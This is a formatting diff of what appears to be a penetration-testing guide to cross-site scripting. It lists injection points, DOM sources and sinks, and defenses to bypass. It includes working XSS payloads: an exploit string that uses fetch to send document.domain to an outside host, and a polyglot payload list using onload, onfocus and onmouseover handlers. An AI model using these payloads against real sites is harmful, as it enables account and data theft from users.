@@ -10,36 +10,46 @@ Cross-site scripting persists because context, parser, and framework edges are c
 ## Attack Surface
 
 **Types**
+
 - Reflected, stored, and DOM-based XSS across web/mobile/desktop shells
 
 **Contexts**
+
 - HTML, attribute, URL, JS, CSS, SVG/MathML, Markdown, PDF
 
 **Frameworks**
+
 - React/Vue/Angular/Svelte sinks, template engines, SSR/ISR
 
 **Defenses to Bypass**
+
 - CSP/Trusted Types, DOMPurify, framework auto-escaping
 
 ## Injection Points
 
 **Server Render**
+
 - Templates (Jinja/EJS/Handlebars), SSR frameworks, email/PDF renderers
 
 **Client Render**
+
 - `innerHTML`/`outerHTML`/`insertAdjacentHTML`, template literals
 - `dangerouslySetInnerHTML`, `v-html`, `$sce.trustAsHtml`, Svelte `{@html}`
 
 **URL/DOM**
+
 - `location.hash`/`search`, `document.referrer`, base href, `data-*` attributes
 
 **Events/Handlers**
+
 - `onerror`/`onload`/`onfocus`/`onclick` and `javascript:` URL handlers
 
 **Cross-Context**
+
 - postMessage payloads, WebSocket messages, local/sessionStorage, IndexedDB
 
 **File/Metadata**
+
 - Image/SVG/XML names and EXIF, office documents processed server/client
 
 ## Context Encoding Rules
@@ -56,9 +66,11 @@ Cross-site scripting persists because context, parser, and framework edges are c
 ### DOM XSS
 
 **Sources**
+
 - `location.*` (hash/search), `document.referrer`, postMessage, storage, service worker messages
 
 **Sinks**
+
 - `innerHTML`/`outerHTML`/`insertAdjacentHTML`, `document.write`
 - `setAttribute`, `setTimeout`/`setInterval` with strings
 - `eval`/`Function`, `new Worker` with blob URLs
@@ -68,6 +80,7 @@ Cross-site scripting persists because context, parser, and framework edges are c
 const q = new URLSearchParams(location.search).get('q');
 results.innerHTML = `<li>${q}</li>`;
 ```
+
 Exploit: `?q=<img src=x onerror=fetch('//x.tld/'+document.domain)>`
 
 ### Mutation XSS
@@ -101,6 +114,7 @@ Server or client templates evaluating expressions (AngularJS legacy, Handlebars 
 ## Polyglot Payloads
 
 Keep a compact set tuned per context:
+
 - **HTML node**: `<svg onload=alert(1)>`
 - **Attr quoted**: `" autofocus onfocus=alert(1) x="`
 - **Attr unquoted**: `onmouseover=alert(1)`
